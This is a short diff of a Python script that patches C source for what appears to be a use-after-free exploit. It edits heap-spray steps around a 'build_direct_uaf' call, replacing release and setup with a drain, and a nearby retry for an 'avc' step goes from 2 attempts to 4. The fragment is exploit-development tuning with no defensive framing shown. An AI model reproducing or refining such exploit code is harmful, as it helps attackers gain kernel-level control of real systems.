@@ -1069,8 +1069,7 @@ def main():
     )
     _sd_new = (
         "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
-        "    spray_release();\n"
-        "    spray_setup();\n"
+        "    spray_drain();\n"
         "    spray_spread(spray_n, spread_ms, spray_buf);"
     )
     if text.count(_sd_old) != 1:
@@ -1408,23 +1407,7 @@ def main():
         die("avc all-cpu block not found")
     text = text.replace(_avc_all_old, _avc_all_new)
 
-    # 1) spray_drain before spray_release+setup (full drain, both)
-    _sd_old2 = (
-        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
-        "    spray_release();\n"
-        "    spray_setup();\n"
-        "    spray_spread(spray_n, spread_ms, spray_buf);"
-    )
-    _sd_new2 = (
-        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
-        "    spray_drain();\n"
-        "    spray_release();\n"
-        "    spray_setup();\n"
-        "    spray_spread(spray_n, spread_ms, spray_buf);"
-    )
-    if text.count(_sd_old2) != 1:
-        die("spray_release+setup block not found")
-    text = text.replace(_sd_old2, _sd_new2)
+    # 1) spray_drain only (fast; no release+setup)
 
     # 2) avc retry: 4 attempts instead of 2
     _retry_old = (
